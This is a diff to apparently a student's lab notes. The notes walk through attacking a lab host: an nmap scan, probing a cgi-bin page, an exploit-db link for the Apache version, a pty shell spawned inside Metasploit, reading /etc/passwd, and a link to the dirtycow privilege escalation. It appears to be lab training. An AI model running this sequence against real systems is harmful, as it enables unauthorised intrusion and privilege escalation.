@@ -4,6 +4,7 @@
 * In kali open two terminal windows
 ```
 * Terminal Window 1
+mkdir week11
 cd week11
 ping 10.0.5.23
 sudo nmap -sS -vvv 10.0.5.23
@@ -15,6 +16,7 @@ cd week11
 curl http://10.0.5.23
 curl http://10.0.5.23/cgi-bin/status
 ```
+* Googled Apache version
 * https://www.exploit-db.com/exploits/34900
 ```
 * Terminal Window 3
@@ -40,7 +42,8 @@ pwd
 ```
 * Terminal Window 3 (in metasploit)
 python -c 'import pty; pty.spawn("/bin/bash")'
-cat /etc/pwd
+pwd
+cat /etc/passwd
 uname -a
 ```
 https://github.com/firefart/dirtycow
